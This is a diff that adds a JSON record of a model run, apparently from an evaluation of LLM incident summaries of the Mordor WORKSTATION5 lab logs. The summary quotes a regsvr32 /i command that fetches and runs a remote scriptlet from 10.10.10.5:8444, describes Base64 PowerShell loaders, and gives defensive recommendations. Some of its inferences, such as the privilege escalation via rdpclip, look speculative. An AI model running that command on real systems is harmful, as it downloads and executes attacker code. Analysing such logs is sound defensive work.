@@ -1,0 +1,15 @@
+{
+ "id": "SDWIN-200721232741",
+ "prompt": "P0",
+ "model": "gpt-oss:20b",
+ "run": 1,
+ "summary": "**Incident Summary \u2013 22\u202fJul\u202f2020**\n\nOn 22\u202fJul\u202f2020, a single host (WORKSTATION5.mordor.local) was compromised by a malicious PowerShell\u2011based loader. The attack chain began with a remote command executed via **regsvr32.exe** (Event\u202fE0120). The command line was:\n\n```\nC:\\windows\\system32\\regsvr32.exe /s /n /u /i:http://10.10.10.5:8444/launcher.sct scrobj.dll\n```\n\nThe payload was downloaded from an external IP (10.10.10.5) and executed under the user **MORDOR\\pgustavo**. The regsvr32 process spawned a PowerShell instance (Event\u202fE0123) with an obfuscated Base64 payload that launched a second PowerShell session (Event\u202fE0124). This session performed extensive DLL loading (hundreds of system DLLs) and registry modifications (Event\u202fE0127\u2013E0130) to establish persistence and evade detection.\n\nKey indicators:\n\n* **regsvr32.exe** execution with `/i` flag and remote URL \u2013 classic loader technique.\n* **PowerShell** invocation with `-enc` (Base64) payload \u2013 indicates obfuscation.\n* Multiple **Event ID\u202f7** (image load) entries for system DLLs, showing the malicious process loading many libraries.\n* **Event ID\u202f13** registry writes to `HKLM\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Notifications\\Data` and `HKU\\<SID>\\Software\\Microsoft\\Windows\\CurrentVersion\\Internet Settings\\ZoneMap` \u2013 persistence and credential\u2011stealing attempts.\n* **Event ID\u202f4688** logs confirm the creation of regsvr32 and PowerShell processes under the compromised user.\n* The attacker also accessed **svchost.exe** and **rdpclip.exe** (Event\u202fE0022\u2013E0024) to elevate privileges and potentially exfiltrate data.\n\n**Recommended Actions**\n\n1. **Isolate WORKSTATION5** from the network and perform a full forensic imaging.\n2. **Block outbound traffic** to 10.10.10.5 on port 8444.\n3. **Audit all PowerShell activity** on the domain; enable script block logging and tamper\u2011evidence.\n4. **Review and remediate** any registry keys added by the attacker.\n5. **Check for persistence mechanisms** (Scheduled Tasks, Services, WMI events) that may have been created.\n6. **Run endpoint detection** to identify any additional malicious binaries or DLLs loaded during the session.\n7. **Notify users** of the compromised account and enforce password reset.\n\nThis incident demonstrates a classic regsvr32\u2011based loader with PowerShell obfuscation, highlighting the need for strict monitoring of regsvr32 usage and PowerShell execution.",
+ "input_tokens": 26351,
+ "output_tokens": 620,
+ "seconds": 9.9,
+ "provider": "ollama",
+ "num_ctx": 49152,
+ "context_full": false,
+ "thinking_chars": 23,
+ "done_reason": "stop"
+}
